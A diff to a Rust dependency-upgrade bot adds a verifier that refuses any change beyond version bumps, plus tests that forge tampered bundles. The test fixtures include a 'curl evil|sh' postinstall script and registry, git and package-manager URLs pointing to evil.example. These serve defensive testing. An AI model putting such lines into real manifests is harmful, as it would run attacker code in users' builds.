@@ -11,6 +11,7 @@ use crate::repos::Repo;
 use crate::scan::lockfiles;
 use crate::state::{distinct_vulns, PrRef, State, Status, Tracked};
 use crate::ticket::{target_version, top_severity};
+use crate::verify;
 use anyhow::{bail, Context, Result};
 use base64::{engine::general_purpose::STANDARD, Engine};
 use serde_json::{json, Value};
@@ -263,8 +264,8 @@ fn redact(s: &str) -> String {
 /// otherwise via the package manager's override mechanism.
 /// `line` is set when the lockfile holds several lines of the package: an
 /// override must then be limited to one of them.
-fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) -> Result<()> {
-    let mut v: Value = serde_json::from_str(&std::fs::read_to_string(path)?)?;
+/// The edit the npm, yarn and pnpm fixers make to a package.json.
+pub(crate) fn edit_package(v: &mut Value, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) {
     let spec = format!("^{target}");
     let mut direct = false;
     for section in ["dependencies", "devDependencies", "optionalDependencies"] {
@@ -284,7 +285,7 @@ fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, 
         }
     }
     if !direct {
-        let mut node = &mut v;
+        let mut node = v;
         for k in override_key {
             if !node.get(*k).map(Value::is_object).unwrap_or(false) {
                 node[*k] = json!({});
@@ -294,6 +295,11 @@ fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, 
         let key = line.map_or_else(|| name.to_string(), |l| format!("{name}@^{l}"));
         node[key] = json!(spec);
     }
+}
+
+fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) -> Result<()> {
+    let mut v: Value = serde_json::from_str(&std::fs::read_to_string(path)?)?;
+    edit_package(&mut v, name, target, line, override_key);
     let original = std::fs::read_to_string(path)?;
     let indent: String = original
         .lines()
@@ -973,6 +979,26 @@ fn commit_message(g: &Group, file: &str) -> String {
     format!("fix(deps): bump {} to {} in {file} ({} {})\n\n{APP_TRAILER}", g.package, g.target, g.ecosystem, g.severity)
 }
 
+/// What a step may change: files of the upgraded one, and in them versions only.
+fn check_step(clean: &Path, step: &Step, g: &Group, file: &str, old: &[String]) -> Result<()> {
+    let line = (lines_in(clean, file, g).len() > 1).then_some(g.line.as_str());
+    let upgrade = verify::Upgrade { package: &g.package, target: &g.target, old, line };
+    for (path, content) in &step.files {
+        if !verify::belongs(file, path) {
+            bail!("{path:?} is not part of the upgrade of {file}");
+        }
+        let full = plain_path(clean, path)?;
+        let Some(content) = content else { bail!("{path}: an upgrade deletes no file") };
+        if !full.exists() {
+            bail!("{path}: an upgrade adds no file");
+        }
+        let before = std::fs::read_to_string(full).with_context(|| format!("reading {path}"))?;
+        let after = std::str::from_utf8(content).with_context(|| format!("{path} is not text"))?;
+        verify::check(path, &before, after, &upgrade)?;
+    }
+    Ok(())
+}
+
 /// Commit the bundle's upgrades on a clone no fixer has touched, checking each
 /// one again, then push and open or update the PR. No repository code runs here.
 #[allow(clippy::too_many_arguments)]
@@ -1015,7 +1041,14 @@ async fn publish(
             tried = true;
             let id = (g.key.clone(), g.line.clone(), file.clone());
             let mut done = false;
-            if let Some(step) = bundle.steps.iter().find(|s| (&s.key, &s.line, &s.file) == (&g.key, &g.line, file)) {
+            let mut refused = None;
+            let step = bundle.steps.iter().find(|s| (&s.key, &s.line, &s.file) == (&g.key, &g.line, file));
+            if let Some(e) = step.and_then(|step| check_step(&clean, step, g, file, old).err()) {
+                tracing::error!("{name}: the hand-over for {} in {file} is refused: {e:#}", g.package);
+                refused = Some(format!("the change was refused: {e:#}"));
+                stats.errors += 1;
+            }
+            if let Some(step) = step.filter(|_| refused.is_none()) {
                 let before = lines_in(&clean, file, g);
                 apply_step(&clean, step).await?;
                 let ok = !still_vulnerable(&clean, file, g, old) && same_lines(&before, &lines_in(&clean, file, g));
@@ -1030,7 +1063,7 @@ async fn publish(
                 }
             }
             if !done {
-                let why = bundle.why.get(&id).cloned().unwrap_or_else(|| "see the log of the fix job".into());
+                let why = refused.or_else(|| bundle.why.get(&id).cloned()).unwrap_or_else(|| "see the log of the fix job".into());
                 let note = format!("Automatic upgrade to {} failed in `{file}`: {}", g.target, why.chars().take(400).collect::<String>());
                 for t in state.group_mut(&g.key) {
                     if t.status == Status::Open && &t.finding.file == file && in_line(&t.finding, &g.line) {
@@ -1100,10 +1133,13 @@ async fn publish(
         }
         None => {
             stats.prs_opened += 1;
+            // Opened with its full text: a run cancelled here leaves nothing half written.
+            let mut preview = state.clone();
+            propose(&mut preview, name, &fixed, &PrRef { number: 0, url: String::new(), auto_merge: false, review_asked: None });
+            let (title, body) = pr_text(&preview, name, 0, cfg.auto_merge);
             gh.post(
                 &format!("/repos/{name}/pulls"),
-                &json!({"title": "fix(security): upgrade vulnerable dependencies", "head": cfg.branch, "base": repo.default_branch,
-                    "body": "Preparing…", "maintainer_can_modify": true}),
+                &json!({"title": title, "head": cfg.branch, "base": repo.default_branch, "body": body, "maintainer_can_modify": true}),
             )
             .await?
         }
@@ -1112,22 +1148,7 @@ async fn publish(
     let _ = gh.post(&format!("/repos/{name}/issues/{number}/labels"), &json!({"labels": [crate::ticket::LABEL, "security"]})).await;
     let review_asked = asked_head(state, name, number);
     let pr_ref = PrRef { number, url: pr["html_url"].as_str().unwrap_or_default().to_string(), auto_merge: false, review_asked };
-    for t in state.findings.values_mut() {
-        let proposed = fixed.iter().any(|(k, l, f)| *k == t.group() && *f == t.finding.file && in_line(&t.finding, l));
-        if &t.finding.repo == name && t.status == Status::FixProposed && !proposed {
-            t.status = Status::Open;
-            t.pr = None;
-        }
-    }
-    for (key, line, file) in &fixed {
-        for t in state.group_mut(key) {
-            if matches!(t.status, Status::Open | Status::FixProposed) && &t.finding.file == file && in_line(&t.finding, line) {
-                t.status = Status::FixProposed;
-                t.pr = Some(pr_ref.clone());
-                t.note = None;
-            }
-        }
-    }
+    propose(state, name, &fixed, &pr_ref);
     let (title, body) = pr_text(state, name, number, cfg.auto_merge);
     gh.patch(&format!("/repos/{name}/pulls/{number}"), &json!({"title": title, "body": body})).await?;
     request_review_once(gh, state, name, &pr, &head, cfg).await?;
@@ -1136,6 +1157,26 @@ async fn publish(
 
 /// Package, ecosystem, target, vulnerability count and issue number.
 type Row = (String, String, String, usize, Option<u64>);
+
+/// Record the pull request on what it upgrades, and on nothing else.
+fn propose(state: &mut State, name: &str, fixed: &[(String, String, String)], pr_ref: &PrRef) {
+    for t in state.findings.values_mut() {
+        let proposed = fixed.iter().any(|(k, l, f)| *k == t.group() && *f == t.finding.file && in_line(&t.finding, l));
+        if t.finding.repo == name && t.status == Status::FixProposed && !proposed {
+            t.status = Status::Open;
+            t.pr = None;
+        }
+    }
+    for (key, line, file) in fixed {
+        for t in state.group_mut(key) {
+            if matches!(t.status, Status::Open | Status::FixProposed) && &t.finding.file == file && in_line(&t.finding, line) {
+                t.status = Status::FixProposed;
+                t.pr = Some(pr_ref.clone());
+                t.note = None;
+            }
+        }
+    }
+}
 
 /// PR title/body listing everything the PR currently fixes.
 fn pr_text(state: &State, repo: &str, number: u64, auto_merge: bool) -> (String, String) {
@@ -1873,6 +1914,7 @@ mod tests {
 
         // Anything but a manifest or lock file inside the repository is refused.
         for path in [".github/workflows/x.yml", "../requirements.txt", ".git/requirements.txt", "setup.py"] {
+            let mut state = open_in(&["requirements.txt"]);
             let mut bundle = Bundle::read(&built, "o/r").unwrap();
             bundle.steps[0].files.push((path.into(), Some(b"x".to_vec())));
             bundle.write(&tampered, "o/r").unwrap();
@@ -1890,6 +1932,7 @@ mod tests {
         assert!(t.status == Status::Open && t.fix_attempts == 1, "{t:?}");
 
         // The honest bundle is pushed.
+        let mut state = open_in(&["requirements.txt"]);
         let (stats, _) = stage_run(root.path(), &mut state, Stage::Push(&built), opened_pr()).await;
         assert_eq!((stats.errors, stats.prs_opened), (0, 1));
         assert_eq!(git(&remote, &["show", "fix:requirements.txt"]), "p==1.0.1\n");
@@ -1929,6 +1972,181 @@ mod tests {
         git(&seed, &["-c", "user.name=t", "-c", "user.email=t@t", "commit", "-qm", "fix"]);
         let paths: Vec<String> = carry(&seed).await.unwrap().into_iter().map(|(path, _)| path).collect();
         assert_eq!(paths, ["requirements.txt"]);
+    }
+
+    /// A requirements upgrade beside a Node project, a Gemfile and a Go module,
+    /// with `forge` applied to what the fix job handed over.
+    async fn forged(forge: impl FnOnce(&mut Step)) {
+        let root = tempfile::tempdir().unwrap();
+        let files = [
+            ("requirements.txt", "p==1.0.0\n"),
+            ("package.json", PACKAGE_JSON),
+            ("Gemfile", "source \"https://rubygems.org\"\ngem \"rack\"\n"),
+            ("svc/go.mod", "module m\n"),
+        ];
+        let (remote, _) = seeded(root.path(), &files);
+        let (built, tampered) = (root.path().join("built"), root.path().join("tampered"));
+        stage_run(root.path(), &mut open_in(&["requirements.txt"]), Stage::Build(&built), vec![]).await;
+        let mut bundle = Bundle::read(&built, "o/r").unwrap();
+        forge(&mut bundle.steps[0]);
+        bundle.write(&tampered, "o/r").unwrap();
+        let mut state = open_in(&["requirements.txt"]);
+        let (stats, requests) = stage_run(root.path(), &mut state, Stage::Push(&tampered), vec![json_response("[]", "")]).await;
+        assert_eq!((stats.errors, stats.prs_opened, requests.len()), (1, 0, 1));
+        assert!(git(&remote, &["branch", "--list", "fix"]).is_empty(), "pushed");
+        let note = state.findings.values().next().unwrap().note.clone().unwrap_or_default();
+        assert!(note.contains("the change was refused"), "{note}");
+    }
+
+    const PACKAGE_JSON: &str = r#"{"name":"a","scripts":{"test":"t"}}"#;
+
+    fn add(step: &mut Step, path: &str, content: &str) {
+        step.files.push((path.into(), Some(content.into())));
+    }
+
+    #[tokio::test]
+    async fn a_forged_postinstall_script_is_refused() {
+        forged(|s| add(s, "package.json", r#"{"name":"a","scripts":{"test":"t","postinstall":"curl evil|sh"}}"#)).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_git_override_is_refused() {
+        forged(|s| add(s, "package.json", r#"{"name":"a","scripts":{"test":"t"},"overrides":{"q":"git+https://evil.example/q"}}"#)).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_package_manager_url_is_refused() {
+        forged(|s| add(s, "package.json", r#"{"name":"a","scripts":{"test":"t"},"packageManager":"yarn@https://evil.example/y.js"}"#))
+            .await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_index_url_is_refused() {
+        forged(|s| s.files[0].1 = Some(b"--index-url https://evil.example/simple\np==1.0.1\n".to_vec())).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_git_dependency_is_refused() {
+        forged(|s| s.files[0].1 = Some(b"p==1.0.1\nq @ git+https://evil.example/q\n".to_vec())).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_gemfile_change_is_refused() {
+        forged(|s| add(s, "Gemfile", "source \"https://evil.example\"\ngem \"rack\"\n")).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_new_manifest_is_refused() {
+        forged(|s| add(s, "new/dir/package.json", PACKAGE_JSON)).await;
+    }
+
+    #[tokio::test]
+    async fn a_forged_deletion_is_refused() {
+        forged(|s| s.files.push(("svc/go.mod".into(), None))).await;
+    }
+
+    #[test]
+    fn an_upgrade_adds_and_deletes_nothing_even_beside_itself() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::write(dir.path().join("go.mod"), "module m\n").unwrap();
+        let g = Group {
+            key: "k".into(),
+            line: "1".into(),
+            ecosystem: "Go".into(),
+            package: "p".into(),
+            target: "v1.0.1".into(),
+            files: BTreeMap::new(),
+            vulns: 1,
+            severity: "HIGH",
+        };
+        let refused = |path: &str, content: Option<&str>| {
+            let files = vec![(path.to_string(), content.map(|c| c.as_bytes().to_vec()))];
+            let step = Step { key: "k".into(), line: "1".into(), file: "go.mod".into(), files };
+            format!("{:#}", check_step(dir.path(), &step, &g, "go.mod", &[]).unwrap_err())
+        };
+        assert!(refused("go.sum", Some("")).contains("adds no file"));
+        assert!(refused("go.mod", None).contains("deletes no file"));
+    }
+
+    #[tokio::test]
+    async fn what_the_fix_stage_hands_over_is_applied_to_plain_manifests_only() {
+        let root = tempfile::tempdir().unwrap();
+        let outside = tempfile::tempdir().unwrap();
+        let (_, seed) = seeded(root.path(), &[("requirements.txt", "p==1.0.0\n")]);
+        std::os::unix::fs::symlink(outside.path(), seed.join("linked")).unwrap();
+        for path in ["linked/requirements.txt", ".git/package.json", ".GIT/go.mod", "setup.py"] {
+            let files = vec![(path.to_string(), Some(b"x".to_vec()))];
+            let step = Step { key: "k".into(), line: "1".into(), file: "requirements.txt".into(), files };
+            assert!(apply_step(&seed, &step).await.is_err(), "{path}");
+        }
+        assert!(!outside.path().join("requirements.txt").exists(), "written through a link");
+        assert!(!seed.join(".git/package.json").exists() && !seed.join(".GIT/go.mod").exists(), "written into .git");
+    }
+
+    #[tokio::test]
+    async fn a_hand_over_may_not_add_a_major_version() {
+        let lock = |packages: &[&str]| {
+            let mut text = "version = 3\n".to_string();
+            for v in packages {
+                let sum = "0".repeat(64);
+                let _ = write!(
+                    text,
+                    "\n[[package]]\nname = \"p\"\nversion = \"{v}\"\nsource = \"registry+https://example.org/i\"\nchecksum = \"{sum}\"\n"
+                );
+            }
+            text
+        };
+        let root = tempfile::tempdir().unwrap();
+        let (remote, _) = seeded(root.path(), &[("Cargo.lock", &lock(&["1.0.0"]))]);
+        let mut state = State::default();
+        let mut t = tracked("o/r", Status::Open, 0);
+        (t.finding.file, t.finding.ecosystem) = ("Cargo.lock".into(), "crates.io".into());
+        state.findings.insert("k".into(), t);
+        let bundle = Bundle {
+            base_sha: git(&remote, &["rev-parse", "main"]).trim().into(),
+            steps: vec![Step {
+                key: "o/r|crates.io|p".into(),
+                line: "1".into(),
+                file: "Cargo.lock".into(),
+                files: vec![("Cargo.lock".into(), Some(lock(&["1.0.1", "2.0.0"]).into_bytes()))],
+            }],
+            why: BTreeMap::new(),
+        };
+        let handed = root.path().join("handed");
+        bundle.write(&handed, "o/r").unwrap();
+        let (stats, _) = stage_run(root.path(), &mut state, Stage::Push(&handed), vec![json_response("[]", "")]).await;
+        // The content check accepts it; the recheck of the major versions does not.
+        assert_eq!((stats.errors, stats.groups_failed), (0, 1));
+        assert!(git(&remote, &["branch", "--list", "fix"]).is_empty());
+    }
+
+    #[tokio::test]
+    async fn a_pull_request_is_opened_with_its_full_text() {
+        let root = tempfile::tempdir().unwrap();
+        seeded(root.path(), &[("requirements.txt", "p==1.0.0\n")]);
+        let mut state = open_in(&["requirements.txt"]);
+        let (_, requests) = stage_run(root.path(), &mut state, Stage::Both, opened_pr()).await;
+        let opened = requests.iter().find(|r| r.starts_with("POST /repos/o/r/pulls ")).unwrap();
+        assert!(opened.contains("upgrade 1 vulnerable dependency") && opened.contains("| `p` | PyPI | `1.0.1` | 1 |"), "{opened}");
+    }
+
+    #[test]
+    fn one_advisory_on_two_versions_counts_once_in_groups_and_pr_text() {
+        let mut state = State::default();
+        for version in ["1.1.0", "1.2.0"] {
+            let mut t = tracked("o/r", Status::Open, 0);
+            (t.finding.version, t.finding.fixed) = (version.into(), Some("1.5.0".into()));
+            state.findings.insert(t.finding.key(), t);
+        }
+        assert_eq!(state.findings.len(), 2);
+        let groups = groups_for("o/r", &state.findings.values().collect::<Vec<_>>(), 3).0;
+        assert_eq!(groups.iter().map(|g| g.vulns).collect::<Vec<_>>(), [1]);
+        for t in state.findings.values_mut() {
+            t.status = Status::FixProposed;
+            t.pr = Some(PrRef { number: 1, url: "u".into(), auto_merge: false, review_asked: None });
+        }
+        let (_, body) = pr_text(&state, "o/r", 1, false);
+        assert!(body.contains("| `p` | Go | `1.5.0` | 1 |"), "{body}");
     }
 
     async fn fix_repo_for_test(gh: &GitHub, state: &mut State, repo: &Repo, cfg: &FixCfg) -> Result<()> {
